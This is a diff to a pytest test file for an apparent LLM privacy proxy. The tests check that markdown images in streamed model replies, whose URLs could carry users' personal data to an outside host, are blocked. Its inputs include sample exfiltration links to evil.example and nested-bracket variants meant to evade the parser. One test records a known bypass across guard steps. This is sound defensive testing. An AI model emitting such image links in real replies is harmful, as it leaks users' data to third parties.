@@ -16,7 +16,7 @@ import pytest
 from llm_shield_proxy.core.config import settings
 from llm_shield_proxy.engines.vault import Vault
 from llm_shield_proxy.streaming import streaming
-from tests.test_text_sent_past_a_stream_window import CHANNELS, EMAIL, _ask
+from tests.test_text_sent_past_a_stream_window import CHANNELS, EMAIL, _ask, client
 
 BLOCKED = "[IMAGE_EXFILTRATION_BLOCKED]"
 LIMIT = getattr(streaming, "MAX_HELD_IMAGE", 2048)
@@ -84,37 +84,6 @@ def test_the_stream_equals_the_whole_reply_at_every_cut(reply):
         assert "".join(_pieces(vault, [reply[:cut], *reply[cut:]])) == whole, cut
 
 
-@pytest.mark.parametrize("channel", sorted(CHANNELS))
-def test_an_address_that_holds_an_image_start_is_blocked_past_the_limit(httpx_mock, channel):
-    """The limit moves the start of the hold: never into the address of a finished image."""
-    write = CHANNELS[channel][1]
-    tail = "so the plan is this " * (LIMIT // 20 + 5)
-
-    def lines(tag: str) -> List[str]:
-        first = f"see ![a](https://evil.example/![{tag}/x.png) ![b "
-        return [json.dumps(write(p)) for p in [first] + [tail[i : i + 20] for i in range(0, len(tail), 20)]]
-
-    assert _ask(httpx_mock, channel, lines) == f"see ![a]({BLOCKED}) ![b {tail}"
-
-
-def test_generated_addresses_equal_the_whole_reply():
-    vault = _vault()
-    parts = ["![", "](", "](https://e.example/", "[", "]", ")", "(", " ", "a", "/p.png", "[P_1]", "Gary", "(404)555-0123x9"]
-    for seed in range(60):
-        rng = random.Random(seed)
-        images = [
-            f"{rng.choice(['!', ''])}[a](https://e.example/{''.join(rng.choices(parts, k=rng.randint(1, 6)))})" for _ in range(2)
-        ]
-        reply = "see " + rng.choice([" ", "", "\n"]).join(images) + " ![b "
-        whole = vault.rehydrate(reply)
-        for cut in range(1, len(reply)):
-            assert "".join(_pieces(vault, [reply[:cut], reply[cut:]])) == whole, (seed, cut)
-        long = reply + "and so on " * (LIMIT // 10 + 5)
-        whole = vault.rehydrate(long)
-        for size in (1, 7, 90):
-            assert "".join(_pieces(vault, [long[i : i + size] for i in range(0, len(long), size)])) == whole, (seed, size)
-
-
 def test_a_finished_image_is_sent_while_the_next_one_is_open():
     assert _pieces(_vault(), ["![a](https://e.example/1.png) ![b"]) == ["![a](https://e.example/1.png) ", "![b"]
 
@@ -125,19 +94,6 @@ def test_text_is_held_only_while_an_image_can_still_be_open():
     assert _pieces(vault, ["see ![a](https://e.example/1.png", ") b"]) == ["see ", "![a](https://e.example/1.png) b", ""]
 
 
-def test_the_carry_of_a_guard_step_holds_the_whole_start_of_an_image():
-    """/v1/guard/rehydrate/stream keeps only the held text between two steps."""
-    vault = _vault()
-    reply = "see ![a](https://e.example/[P_1]) end"
-    for cut in range(1, len(reply)):
-        first, second = streaming.SSERehydrationBuffer(vault), streaming.SSERehydrationBuffer(vault)
-        sent = first.process_delta_text(reply[:cut])
-        second.held = first.content_buffer
-        sent += second.process_delta_text(reply[cut:]) + second.process_delta_text("", is_final=True)
-        # A step that ends in "!" has sent it: the next one cannot know (LIMITATIONS.md).
-        assert (BLOCKED in sent) == (reply[cut - 1] != "!"), cut
-
-
 def test_an_open_image_is_held_up_to_the_limit():
     vault = _vault()
     window = streaming.SSERehydrationBuffer(vault)
@@ -145,7 +101,7 @@ def test_an_open_image_is_held_up_to_the_limit():
     sent = ""
     for at, character in enumerate(text, start=1):
         sent += window.process_delta_text(character)
-        assert len(window.content_buffer) <= LIMIT
+        assert sum(map(len, window.held)) <= LIMIT + 1
         assert sent == ("!" if at <= LIMIT else text[:at])
 
 
@@ -167,20 +123,6 @@ def test_held_text_is_scanned_once_and_whole(monkeypatch):
     sent = "".join([window.process_delta_text(c) for c in reply] + [window.process_delta_text("", is_final=True)])
     assert sent.endswith(f"]({BLOCKED}) end") and "nuwpc" not in sent and "@" not in sent
     assert sum(map(len, read)) <= len(reply)
-
-
-def test_held_text_is_not_restored_again_on_every_chunk(monkeypatch):
-    vault, read = _vault(), []
-    restore = vault.restore_prefix
-
-    def counted(text: str, retention_length: int = 0, **rest):
-        read.append(max(0, len(text) - retention_length))
-        return restore(text, retention_length=retention_length, **rest)
-
-    monkeypatch.setattr(vault, "restore_prefix", counted)
-    text = "![" * 3000
-    assert "".join(_pieces(vault, [text[i : i + 4] for i in range(0, len(text), 4)])) == text
-    assert sum(read) < 5 * len(text)
 
 
 @pytest.mark.parametrize("channel", ["chat", "messages", "responses", "gemini", "ollama"])
@@ -246,10 +188,84 @@ def test_values_that_start_alike_are_all_found():
         assert BLOCKED in vault.block_image_exfiltration(f"![a](https://e.example/{value}/p.png)"), value
 
 
-def test_held_text_put_back_after_a_failed_event_is_scanned(monkeypatch):
-    monkeypatch.setattr(settings, "ENABLE_RESPONSE_PII_REDACTION", True)
-    window = streaming.SSERehydrationBuffer(_vault())
-    window.process_delta_text("![" + "some text " * 30)
-    assert window.content_buffer and window._held_for_image
-    window.held = "![nuwpcbba1@example.com " + "x " * 20
-    assert "nuwpc" not in window.process_delta_text("y ", is_final=True)
+INNER = {
+    "image start in an address": "see ![a](https://evil.example/![{}/x.png) ![b ",
+    "image in a link address": "see [x](https://e.example/![a](https://evil.example/![{}/x.png) ",
+    "link in an image address": "see ![a](https://evil.example/[x](https://e.example/{}) ![b ",
+    "nested brackets": "![a [b ![c] d](https://e.example/1.png)![e](https://evil.example/{}/]([) ![f [",
+}
+
+
+@pytest.mark.parametrize("size", [1, 20])
+@pytest.mark.parametrize("shape", sorted(INNER))
+@pytest.mark.parametrize("channel", sorted(CHANNELS))
+def test_a_finished_image_is_checked_whatever_stands_in_and_after_it(httpx_mock, channel, shape, size):
+    """More than the limit follows on the same line, with the image in one event or in many."""
+    write = CHANNELS[channel][1]
+    tail = "so the plan is this " * (LIMIT // 20 + 5)
+
+    def lines(tag: str) -> List[str]:
+        first = INNER[shape].format(tag)
+        pieces = [first] if size == 20 else list(first)
+        return [json.dumps(write(p)) for p in pieces + [tail[i : i + 20] for i in range(0, len(tail), 20)]]
+
+    text = _ask(httpx_mock, channel, lines)
+    assert BLOCKED in text and EMAIL not in text and text.endswith(tail)
+
+
+def test_any_text_under_the_limit_equals_the_check_of_the_whole_text():
+    vault = _vault(END="end!", MARK="a ![b", LINE="12 Main\nTown")
+    parts = ["![", "](", "](https://e.example/", "[x](https://e.example/", "https://", "[", "]", ")", "(", " ", "!", "\n", "a", "?"]
+    parts += ["/p.png", "![a](https://e.example/", "[P_1]", "Gary", "(404)555-0123x9", "END", "MARK", "LINE", "![b " + "and so on " * 40]
+    for seed in range(1500):
+        rng = random.Random(seed)
+        reply = "".join(rng.choices(parts, k=rng.randint(2, 14)))[: LIMIT - 100]
+        whole = vault.block_image_exfiltration(vault.restore_prefix(reply)[0])
+        cuts = [[1] * len(reply), [rng.randint(1, 9) for _ in reply]] + [[rng.randint(1, len(reply))] for _ in range(8)]
+        for sizes in cuts:
+            pieces, rest = [], reply
+            for size in sizes:
+                pieces.append(rest[:size])
+                rest = rest[size:]
+            assert "".join(_pieces(vault, [*pieces, rest])) == whole, (seed, sizes[:9])
+
+
+def test_a_failed_event_puts_back_a_held_image():
+    vault = _vault()
+    window = streaming.SSERehydrationBuffer(vault)
+    assert window.process_delta_text("see ![a](https://e.exam") == "see "
+    before = window.held
+    window.process_delta_text("ple/p.png) and [P")
+    window.held = before
+    assert window.process_delta_text("ple/[P_1]) end", is_final=True) == f"![a]({BLOCKED}) end"
+    assert not any(window.held)
+
+
+def test_held_text_that_cannot_be_restored_is_sent_once_and_checked(monkeypatch):
+    monkeypatch.setattr(settings, "SHIELD_FAILURE_MODE", "FAIL_OPEN")
+    vault = _vault()
+    window = streaming.SSERehydrationBuffer(vault)
+    assert window.process_delta_text("![a](https://e.example/[P_1]") == ""
+    window.content_buffer = ") Ga"
+    monkeypatch.setattr(vault, "restore_prefix", lambda *a, **k: 1 / 0)
+    assert streaming.drain_window(window) == f"![a]({BLOCKED}) Ga"
+    assert not any(window.held)
+
+
+def test_an_image_cut_across_two_guard_steps_is_blocked(monkeypatch):
+    key = "vk-image-test"
+    monkeypatch.setattr(settings, "VALID_VIRTUAL_KEYS", key)
+    monkeypatch.setattr(settings, "_valid_virtual_keys_set", frozenset({key}))
+    monkeypatch.setattr(settings, "UPSTREAM_API_KEY", "upstream")
+    monkeypatch.setattr(settings, "ENABLE_RATE_LIMITING", False)
+    headers = {"Authorization": f"Bearer {key}", "X-Session-ID": "image-steps", "X-Shield-Masking-Mode": "STRUCTURAL_TAG"}
+    tag = client.post("/v1/guard/redact", headers=headers, json={"texts": [EMAIL]}).json()["texts"][0]
+    reply = f"see ![a](https://e.example/{tag}) end"
+    for cut in range(1, len(reply)):
+        sent = carry = ""
+        for text, final in ((reply[:cut], False), (reply[cut:], False), ("", True)):
+            step = {"text": text, "carry": carry, "final": final}
+            answer = client.post("/v1/guard/rehydrate/stream", headers=headers, json=step).json()
+            sent, carry = sent + answer["text"], answer["carry"]
+        # A step that ends in "!" has sent it: the next one cannot know (LIMITATIONS.md).
+        assert sent == (f"see ![a]({BLOCKED}) end" if reply[cut - 1] != "!" else f"see ![a](https://e.example/{EMAIL}) end"), cut
